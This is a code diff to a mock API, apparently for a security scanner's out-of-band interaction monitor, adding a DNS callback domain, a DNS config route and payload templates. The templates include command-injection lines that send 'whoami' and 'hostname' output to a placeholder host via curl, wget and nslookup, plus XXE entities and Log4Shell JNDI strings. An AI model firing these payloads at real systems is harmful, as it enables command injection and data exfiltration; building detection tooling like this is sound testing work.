@@ -1065,6 +1065,7 @@ interface MockOob {
   note?: string;
   interactions: Record<string, unknown>[];
   http_url: string;
+  dns_domain?: string;
   payloads: Record<string, string>;
 }
 const mockOob: MockOob[] = [];
@@ -1077,12 +1078,18 @@ function mockOobView(tok: string, note: string): MockOob {
     note,
     interactions: [],
     http_url: base,
+    dns_domain: tok + ".oob.example.com",
     payloads: {
       http_ssrf: base,
       curl: "curl " + base + "/$(whoami)",
       wget_dns: "wget http://" + host + "/api/public/oob/" + tok + "/`hostname`",
       xxe: '<!ENTITY % x SYSTEM "' + base + '/xxe"> %x;',
       log4shell_url: "${jndi:ldap://" + host + "/" + tok + "}",
+      dns_domain: tok + ".oob.example.com",
+      dns_curl: "curl http://" + tok + ".oob.example.com/",
+      dns_nslookup: "nslookup $(whoami)." + tok + ".oob.example.com",
+      log4shell_dns: "${jndi:dns://" + tok + ".oob.example.com}",
+      xxe_dns: '<!ENTITY % x SYSTEM "http://' + tok + '.oob.example.com/x"> %x;',
     },
   };
 }
@@ -1227,6 +1234,16 @@ function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Re
     };
   }
   // #6 OOB 带外监测
+  if (path === "/oob/dns-config") {
+    if (m === "PUT")
+      return {
+        enabled: !!b.enabled,
+        zone: String(b.zone ?? ""),
+        listen: String(b.listen ?? ""),
+        answer_ip: String(b.answer_ip ?? ""),
+      };
+    return { enabled: false, zone: "oob.example.com", listen: "", answer_ip: "" };
+  }
   if (path === "/oob/register" && m === "POST") {
     const tok = Math.random().toString(16).slice(2, 10);
     const t = mockOobView(tok, typeof b.note === "string" ? b.note : "");
